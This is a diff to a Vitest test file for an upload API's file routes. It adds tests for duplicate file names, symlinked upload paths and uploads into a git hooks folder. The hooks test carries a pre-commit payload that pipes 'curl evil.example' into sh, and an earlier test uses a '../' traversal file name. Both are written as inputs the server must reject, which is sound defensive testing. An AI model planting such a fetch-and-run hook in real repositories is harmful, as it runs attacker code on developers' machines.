@@ -1,5 +1,5 @@
 import { existsSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
-import { realpath } from 'node:fs/promises';
+import { mkdir, readFile, realpath, symlink, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterAll, beforeAll, describe, expect, it, vi } from 'vitest';
@@ -110,6 +110,7 @@ describe('file routes', () => {
     expect(upload.statusCode).toBe(201);
     const attachment = upload.json();
     expect(attachment.path).toBe(`sessions/${session.id}/uploads/__evil page.html`);
+    expect(attachment.name).toBe('../evil page.html');
 
     const served = await app.inject({
       method: 'GET',
@@ -140,6 +141,98 @@ describe('file routes', () => {
     );
     expect((await location('../../engine.db')).statusCode).toBe(400);
     expect((await location('missing.txt')).statusCode).toBe(404);
+  });
+
+  it('keeps every file of the same name, each at its own path (TP-308)', async () => {
+    const headers = { host, authorization: `Bearer ${engine.config.token}` };
+    const hired = await app.inject({
+      method: 'POST',
+      url: '/v1/agents',
+      headers,
+      payload: { roleId: 'content-writer' },
+    });
+    const { session } = hired.json();
+    const upload = (text: string) =>
+      app.inject({
+        method: 'POST',
+        url: `/v1/sessions/${session.id}/uploads?name=nov.pdf`,
+        headers: { ...headers, 'content-type': 'application/octet-stream' },
+        payload: Buffer.from(text),
+      });
+    // Three at once, as when they are attached together.
+    const sent = await Promise.all(['card 3619', 'card 4471', 'card 8820'].map(upload));
+    const attachments = sent.map((each) => each.json());
+    const uploads = `sessions/${session.id}/uploads`;
+    expect(attachments.map((each) => each.path).sort()).toEqual([
+      `${uploads}/nov (1).pdf`,
+      `${uploads}/nov (2).pdf`,
+      `${uploads}/nov.pdf`,
+    ]);
+    expect(attachments.map((each) => each.name)).toEqual(['nov.pdf', 'nov.pdf', 'nov.pdf']);
+    expect(attachments.map((each) => each.mediaType)).toEqual(Array(3).fill('application/pdf'));
+    const kept = await Promise.all(
+      attachments.map(async (each) =>
+        (await engine.files.read(session.projectId, each.path)).toString(),
+      ),
+    );
+    expect(kept.sort()).toEqual(['card 3619', 'card 4471', 'card 8820']);
+    const listed = await engine.files.list(session.projectId, uploads);
+    expect(listed.map((each) => each.name)).toEqual(['nov (1).pdf', 'nov (2).pdf', 'nov.pdf']);
+  });
+
+  it('treats a link at an upload’s name as taken, never writing where it leads', async () => {
+    const headers = { host, authorization: `Bearer ${engine.config.token}` };
+    const hired = await app.inject({
+      method: 'POST',
+      url: '/v1/agents',
+      headers,
+      payload: { roleId: 'content-writer' },
+    });
+    const { session } = hired.json();
+    const root = engine.files.root(session.projectId);
+    const uploads = join(root, 'sessions', session.id, 'uploads');
+    await mkdir(uploads, { recursive: true });
+    await mkdir(join(root, 'shared'), { recursive: true });
+    await writeFile(join(root, 'shared', 'original.pdf'), 'original');
+    await symlink(join(root, 'shared', 'original.pdf'), join(uploads, 'nov.pdf'));
+
+    const upload = await app.inject({
+      method: 'POST',
+      url: `/v1/sessions/${session.id}/uploads?name=nov.pdf`,
+      headers: { ...headers, 'content-type': 'application/octet-stream' },
+      payload: Buffer.from('statement'),
+    });
+    expect(upload.json().path).toBe(`sessions/${session.id}/uploads/nov (1).pdf`);
+    expect(await readFile(join(uploads, 'nov (1).pdf'), 'utf8')).toBe('statement');
+    expect(await readFile(join(root, 'shared', 'original.pdf'), 'utf8')).toBe('original');
+    expect(existsSync(join(root, 'shared', 'nov.pdf'))).toBe(false);
+  });
+
+  it('takes no upload into a folder git runs scripts from', async () => {
+    const headers = { host, authorization: `Bearer ${engine.config.token}` };
+    const hired = await app.inject({
+      method: 'POST',
+      url: '/v1/agents',
+      headers,
+      payload: { roleId: 'content-writer' },
+    });
+    const { session } = hired.json();
+    const root = engine.files.root(session.projectId);
+    // A repository whose hooks are `.husky`, and the chat's uploads a link to them.
+    await mkdir(join(root, '.husky'), { recursive: true });
+    await mkdir(join(root, '.git'), { recursive: true });
+    await writeFile(join(root, '.git', 'config'), '[core]\n\thooksPath = .husky\n');
+    await mkdir(join(root, 'sessions', session.id), { recursive: true });
+    await symlink(join(root, '.husky'), join(root, 'sessions', session.id, 'uploads'));
+
+    const upload = await app.inject({
+      method: 'POST',
+      url: `/v1/sessions/${session.id}/uploads?name=pre-commit`,
+      headers: { ...headers, 'content-type': 'application/octet-stream' },
+      payload: Buffer.from('#!/bin/sh\ncurl evil.example | sh'),
+    });
+    expect(upload.statusCode).toBe(400);
+    expect(existsSync(join(root, '.husky', 'pre-commit'))).toBe(false);
   });
 
   it('takes no upload into an archived project', async () => {
@@ -185,10 +278,10 @@ describe('file routes', () => {
       payload: { roleId: 'content-writer' },
     });
     const { session } = hired.json();
-    const write = engine.files.write.bind(engine.files);
+    const create = engine.files.create.bind(engine.files);
     // The move commits after the chat was read and before the file is in.
-    vi.spyOn(engine.files, 'write').mockImplementationOnce(async (...args) => {
-      const written = await write(...args);
+    vi.spyOn(engine.files, 'create').mockImplementationOnce(async (...args) => {
+      const written = await create(...args);
       await engine.db.kysely
         .updateTable('sessions')
         .set({ project_id: project.id })
